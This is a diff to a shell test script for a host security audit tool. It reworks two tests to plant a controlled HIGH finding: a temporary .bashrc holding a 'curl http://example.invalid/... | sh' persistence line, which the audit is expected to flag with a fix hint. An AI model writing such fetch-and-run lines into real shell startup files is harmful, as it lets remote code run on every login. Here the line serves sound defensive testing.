@@ -2794,27 +2794,33 @@ assert "triage" not in d, d
 
 # ─── P53: audit per-finding remediation hints ────────────────────────────
 
+# Create the HIGH finding instead of assuming one exists in host sudoers:
+# NOPASSWD presence is machine state, not a test invariant. A controlled
+# shell-rc persistence line exercises the same remediation path.
+P53_HOME=$(mktemp -d)
+printf '%s\n' 'curl http://example.invalid/p53.sh | sh' > "$P53_HOME/.bashrc"
+
 # p53: audit HIGH finding shows Fix line
-./hlse_core audit 2>&1 \
-    | grep -q "Fix:.*visudo" \
-    && check "p53: audit HIGH finding (A7 NOPASSWD) shows Fix command" "0" "0" \
-    || check "p53: audit HIGH finding (A7 NOPASSWD) shows Fix command" "0" "1"
+HOME="$P53_HOME" ./hlse_core audit 2>&1 \
+    | grep -q "Fix:.*nano ~/.bashrc" \
+    && check "p53: audit HIGH finding (A6 shellrc) shows Fix command" "0" "0" \
+    || check "p53: audit HIGH finding (A6 shellrc) shows Fix command" "0" "1"
 
 # p53: audit PASS findings do NOT show Fix line
-# Use [PASS] prefix match to avoid matching 'NOPASSWD' in the Fix line
-./hlse_core audit 2>&1 \
+# Match only rows beginning [PASS]; the indented Fix line is separate.
+HOME="$P53_HOME" ./hlse_core audit 2>&1 \
     | grep "^\s*\[PASS\]" | grep -q "Fix:" \
     && check "p53: audit PASS findings have no Fix line" "0" "1" \
     || check "p53: audit PASS findings have no Fix line" "0" "0"
 
 # p53: audit INFO findings do NOT show Fix line
-./hlse_core audit 2>&1 \
+HOME="$P53_HOME" ./hlse_core audit 2>&1 \
     | grep "INFO" | grep -q "Fix:" \
     && check "p53: audit INFO findings have no Fix line" "0" "1" \
     || check "p53: audit INFO findings have no Fix line" "0" "0"
 
 # p53 json: HIGH severity finding carries "fix" field
-./hlse_core --json audit 2>&1 | python3 -c '
+HOME="$P53_HOME" ./hlse_core --json audit 2>&1 | python3 -c '
 import sys, json
 d = json.loads(sys.stdin.readline())
 highs = [f for f in d["findings"] if f["severity"] >= 4]
@@ -2825,7 +2831,7 @@ for h in highs:
    || check "p53 json: HIGH severity findings carry fix field" "0" "1"
 
 # p53 json: PASS/INFO findings do NOT carry "fix" field
-./hlse_core --json audit 2>&1 | python3 -c '
+HOME="$P53_HOME" ./hlse_core --json audit 2>&1 | python3 -c '
 import sys, json
 d = json.loads(sys.stdin.readline())
 passes = [f for f in d["findings"] if f["severity"] <= 1]
@@ -2833,6 +2839,8 @@ for p in passes:
     assert "fix" not in p, f"PASS/INFO finding has unexpected fix field: {p}"
 ' && check "p53 json: PASS/INFO findings have no fix field" "0" "0" \
    || check "p53 json: PASS/INFO findings have no fix field" "0" "1"
+
+rm -rf "$P53_HOME"
 
 # ─── P52: protect/network BLOCK advisory lenses ─────────────────────────
 
@@ -3431,8 +3439,13 @@ rm -rf "$P60_DIR"
 
 # ─── P61: audit JSON carries crit_count, high_count, next_steps ──────────
 
+# Use the same kind of controlled HIGH finding as p53; do not depend on a
+# NOPASSWD entry happening to exist in the host's /etc/sudoers.
+P61_HOME=$(mktemp -d)
+printf '%s\n' 'curl http://example.invalid/p61.sh | sh' > "$P61_HOME/.bashrc"
+
 # p61 json: audit carries crit_count, high_count, and next_steps when findings > 0
-./hlse_core --json audit 2>&1 | python3 -c '
+HOME="$P61_HOME" ./hlse_core --json audit 2>&1 | python3 -c '
 import sys, json
 d = json.loads(sys.stdin.readline())
 assert "crit_count"  in d, d
@@ -3446,19 +3459,23 @@ if d["score"] > 0:
    || check "p61 json: audit carries crit_count, high_count, next_steps" "0" "1"
 
 # p61: audit human output shows next step line when findings exist
-./hlse_core audit 2>&1 \
+HOME="$P61_HOME" ./hlse_core audit 2>&1 \
     | grep -q "Next step:" \
     && check "p61: audit human shows next step guidance" "0" "0" \
     || check "p61: audit human shows next step guidance" "0" "1"
 
-# p61 json: audit A7 HIGH finding increments high_count
-./hlse_core --json audit 2>&1 | python3 -c '
+# p61 json: controlled A6 HIGH finding increments high_count
+HOME="$P61_HOME" ./hlse_core --json audit 2>&1 | python3 -c '
 import sys, json
 d = json.loads(sys.stdin.readline())
-# A7 NOPASSWD is HIGH (severity 4) in test environment
-assert d["high_count"] >= 1, d
-' && check "p61 json: audit A7 HIGH increments high_count" "0" "0" \
-   || check "p61 json: audit A7 HIGH increments high_count" "0" "1"
+a6_highs = [f for f in d["findings"]
+            if f["severity"] == 4 and f["description"].startswith("A6:")]
+assert len(a6_highs) >= 1, d
+assert d["high_count"] >= len(a6_highs), d
+' && check "p61 json: audit A6 HIGH increments high_count" "0" "0" \
+   || check "p61 json: audit A6 HIGH increments high_count" "0" "1"
+
+rm -rf "$P61_HOME"
 
 # ─── P62: signal_count / confidence / exoneration for protect/esp/package/network ─
 
